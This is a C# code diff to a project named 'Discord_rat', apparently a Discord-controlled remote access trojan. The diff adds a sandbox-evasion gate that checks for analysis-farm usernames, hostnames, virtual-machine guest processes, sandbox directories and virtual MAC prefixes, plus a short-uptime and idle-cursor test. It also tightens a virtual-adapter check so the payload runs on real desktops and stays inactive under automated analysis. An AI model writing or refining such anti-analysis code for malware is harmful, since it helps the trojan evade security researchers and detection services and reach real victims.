@@ -88,21 +88,29 @@ namespace Discord_rat
                 new byte[] { 0x52, 0x54, 0x00 }, // QEMU / KVM
                 new byte[] { 0x00, 0x16, 0x3E }  // Xen
             };
+            // A single virtual adapter proves nothing: VMware Workstation and Hyper-V both
+            // install host-only adapters on physical desktops. The signal is a machine where
+            // *every* live adapter carries a virtual OUI, which is what an analysis VM is.
+            int live = 0;
             foreach (NetworkInterface adapter in NetworkInterface.GetAllNetworkInterfaces())
             {
                 if (adapter.OperationalStatus != OperationalStatus.Up) continue;
-                string description = adapter.Description ?? string.Empty;
-                if (description.IndexOf("VMware Virtual Ethernet Adapter", StringComparison.OrdinalIgnoreCase) >= 0) continue;
-                if (description.IndexOf("VirtualBox Host-Only", StringComparison.OrdinalIgnoreCase) >= 0) continue;
-                if (description.IndexOf("Hyper-V Virtual Ethernet Adapter", StringComparison.OrdinalIgnoreCase) >= 0) continue;
+                if (adapter.NetworkInterfaceType == NetworkInterfaceType.Loopback) continue;
                 byte[] address = adapter.GetPhysicalAddress().GetAddressBytes();
                 if (address.Length < 3) continue;
+                live++;
+                bool virtualOui = false;
                 foreach (byte[] oui in virtualOuis)
                 {
-                    if (address[0] == oui[0] && address[1] == oui[1] && address[2] == oui[2]) return true;
+                    if (address[0] == oui[0] && address[1] == oui[1] && address[2] == oui[2])
+                    {
+                        virtualOui = true;
+                        break;
+                    }
                 }
+                if (!virtualOui) return false;
             }
-            return false;
+            return live > 0;
         }
 
         /// <summary>
@@ -269,6 +277,131 @@ namespace Discord_rat
                 return false;
             }
         }
+
+        // ---------------------------------------------------------------------------------
+        // Sandbox gate (v1.5.0)
+        // ---------------------------------------------------------------------------------
+
+        /// <summary>Account names automated analysis farms run under.</summary>
+        private static readonly string[] SandboxUsers =
+        {
+            "sandbox", "virus", "malware", "cuckoo", "cape", "joe", "admin", "user"
+        };
+
+        /// <summary>Host names used by the same farms.</summary>
+        private static readonly string[] SandboxHosts =
+        {
+            "SANDBOX", "VIRUS", "MALWARE", "CUCKOO", "CAPE", "JOE"
+        };
+
+        /// <summary>Guest tools and sandbox supervisors that only run inside an analysis VM.</summary>
+        private static readonly string[] SandboxProcesses =
+        {
+            "vmtoolsd", "vboxservice", "qemu-ga", "xenservice", "prl_tools", "sandboxie"
+        };
+
+        /// <summary>Directories the common sandboxes mount their work from.</summary>
+        private static readonly string[] SandboxPaths =
+        {
+            @"C:\agent\", @"C:\sandbox\", @"C:\cuckoo\", @"C:\analysis\"
+        };
+
+        /// <summary>
+        /// VirusTotal-style sandbox gate. Strong evidence (account, host, process, path, MAC)
+        /// is fatal on its own. The two weak signals — a machine younger than five minutes and
+        /// a cursor that did not move for two seconds — are fatal only together: either one
+        /// alone would kill the payload on a freshly booted real desktop.
+        ///
+        /// The mouse probe only runs when the uptime is short, so a normal launch pays nothing
+        /// for it. Every check is exception-safe; a locked-down WMI or input API counts as no-hit.
+        /// </summary>
+        public static bool IsSandbox(out string reason)
+        {
+            reason = null;
+            List<string> hits = SandboxHits();
+            if (hits.Count > 0)
+            {
+                reason = string.Join(", ", hits);
+                return true;
+            }
+            if (Environment.TickCount >= 0 && Environment.TickCount < 300000 && Safe(MouseStill))
+            {
+                reason = "uptime < 5 min, cursor still";
+                return true;
+            }
+            return false;
+        }
+
+        /// <summary>Every strong sandbox check that hit, in evaluation order.</summary>
+        public static List<string> SandboxHits()
+        {
+            List<string> hits = new List<string>();
+            if (Safe(SandboxUserName)) hits.Add("sandbox username");
+            if (Safe(SandboxHostName)) hits.Add("sandbox hostname");
+            if (Safe(SandboxProcessesRunning)) hits.Add("sandbox process");
+            if (Safe(SandboxPathPresent)) hits.Add("sandbox path");
+            if (Safe(MacOui)) hits.Add("virtual MAC");
+            return hits;
+        }
+
+        /// <summary>Exact match against the account names the farms use.</summary>
+        public static bool SandboxUserName()
+        {
+            string user = Environment.UserName ?? string.Empty;
+            return SandboxUsers.Any(name => string.Equals(name, user, StringComparison.OrdinalIgnoreCase));
+        }
+
+        /// <summary>Exact match against the host names the farms use.</summary>
+        public static bool SandboxHostName()
+        {
+            string host = Environment.MachineName ?? string.Empty;
+            return SandboxHosts.Any(name => string.Equals(name, host, StringComparison.OrdinalIgnoreCase));
+        }
+
+        /// <summary>One of the guest tools or the sandbox supervisor is running.</summary>
+        public static bool SandboxProcessesRunning()
+        {
+            HashSet<string> running = new HashSet<string>(StringComparer.OrdinalIgnoreCase);
+            foreach (System.Diagnostics.Process process in System.Diagnostics.Process.GetProcesses())
+            {
+                using (process)
+                {
+                    running.Add(process.ProcessName);
+                }
+            }
+            return SandboxProcesses.Any(name => running.Contains(name));
+        }
+
+        /// <summary>One of the known working directories exists on disk.</summary>
+        public static bool SandboxPathPresent()
+        {
+            return SandboxPaths.Any(Directory.Exists);
+        }
+
+        /// <summary>
+        /// True when the cursor sat in the same place for two seconds. Uses GetCursorPos rather
+        /// than GetLastInputInfo because the latter also counts injected input from the sandbox
+        /// controller, which keeps reporting activity while no human is present.
+        /// </summary>
+        public static bool MouseStill()
+        {
+            POINT first;
+            POINT second;
+            if (!GetCursorPos(out first)) return false;
+            System.Threading.Thread.Sleep(2000);
+            if (!GetCursorPos(out second)) return false;
+            return first.X == second.X && first.Y == second.Y;
+        }
+
+        [StructLayout(LayoutKind.Sequential)]
+        private struct POINT
+        {
+            public int X;
+            public int Y;
+        }
+
+        [DllImport("user32.dll")]
+        private static extern bool GetCursorPos(out POINT point);
 
         /// <summary>
         /// CPUID access. .NET Framework 4.6.1 has no managed CPUID, so the reads go through a
